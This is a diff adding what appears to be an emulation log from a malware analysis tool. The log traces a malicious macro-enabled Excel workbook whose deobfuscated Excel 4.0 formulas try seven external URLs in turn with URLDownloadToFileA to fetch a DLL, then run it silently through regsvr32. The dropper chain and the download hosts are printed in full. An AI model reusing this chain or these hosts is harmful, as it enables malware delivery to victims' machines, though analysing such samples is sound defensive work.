@@ -1,0 +1,26 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: EGDGB!F1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: EGDGB!F1
+XLM:F5                                           , FullEvaluation    , FORMULA("e",Tfvv!I12)
+XLM:F5                                           , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://appleinfoway.com/venv/5Pp/"",""..\ujg.dll"",0,0)",F7)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://appleinfoway.com/venv/5Pp/","..\ujg.dll",0,0) -> 0 [PartialEvaluation]
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS1<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://www.atelierkikala.com/Facebook/vXY2sLFfbSSCTh/"",""..\ujg.dll"",0,0))",F9)
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS2<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://astrogurusunilbarmola.com/css/ucDJnRTACskNjrZOHr/"",""..\ujg.dll"",0,0))",F11)
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS3<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://atters.net/cgi-bin/0yIPlpXo3156/"",""..\ujg.dll"",0,0))",F13)
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS4<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://www.andrarose.com/wp-admin/9NE3hpWhdggun0YLeQ0/"",""..\ujg.dll"",0,0))",F15)
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS5<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://ara-choob.com/data1/yPQ8/"",""..\ujg.dll"",0,0))",F17)
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS6<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://asyadegirmen.com/Template/aweTuOE/"",""..\ujg.dll"",0,0))",F19)
+XLM:F5                                           , FullEvaluation    , FORMULA("IF(BFVS7<0, CLOSE(0),)",F21)
+XLM:F5                                           , FullEvaluation    , FORMULA("EXEC(""C:\Windows\SysWow64\regsvr32.exe -s ..\ujg.dll"")",F23)
+XLM:F5                                           , FullEvaluation    , FORMULA("RETURN()",F28)
+XLM:F5                                           , FullEvaluation    , false
+XLM:F7                                           , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://appleinfoway.com/venv/5Pp/","..\ujg.dll",0,0)
+XLM:F9                                           , FullEvaluation    , IF(BFVS1<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://www.atelierkikala.com/Facebook/vXY2sLFfbSSCTh/","..\ujg.dll",0,0))
+XLM:F11                                          , FullEvaluation    , IF(BFVS2<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://astrogurusunilbarmola.com/css/ucDJnRTACskNjrZOHr/","..\ujg.dll",0,0))
+XLM:F13                                          , FullEvaluation    , IF(BFVS3<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://atters.net/cgi-bin/0yIPlpXo3156/","..\ujg.dll",0,0))
+XLM:F15                                          , FullEvaluation    , IF(BFVS4<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://www.andrarose.com/wp-admin/9NE3hpWhdggun0YLeQ0/","..\ujg.dll",0,0))
+XLM:F17                                          , FullEvaluation    , IF(BFVS5<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://ara-choob.com/data1/yPQ8/","..\ujg.dll",0,0))
+XLM:F19                                          , FullEvaluation    , IF(BFVS6<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://asyadegirmen.com/Template/aweTuOE/","..\ujg.dll",0,0))
+XLM:F21                                          , FullEvaluation    , IF(BFVS7<0,CLOSE(0),)
+XLM:F23                                          , HostAction        , EXEC("C:\Windows\SysWow64\regsvr32.exe -s ..\ujg.dll")
+XLM:F28                                          , FullEvaluation    , RETURN()
